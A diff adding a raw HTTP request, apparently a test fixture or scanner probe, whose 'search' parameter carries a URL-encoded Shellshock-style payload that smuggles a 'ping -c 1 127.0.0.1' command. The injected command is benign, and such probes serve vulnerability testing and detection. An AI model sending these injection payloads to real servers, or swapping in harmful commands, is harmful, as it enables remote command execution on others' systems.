@@ -1,0 +1,4 @@
+GET /a?search="()%20{%20:;};%20ping%20-c%201%20127.0.0.1" HTTP/1.1
+Host: demo.example.com
+Connection: close
+
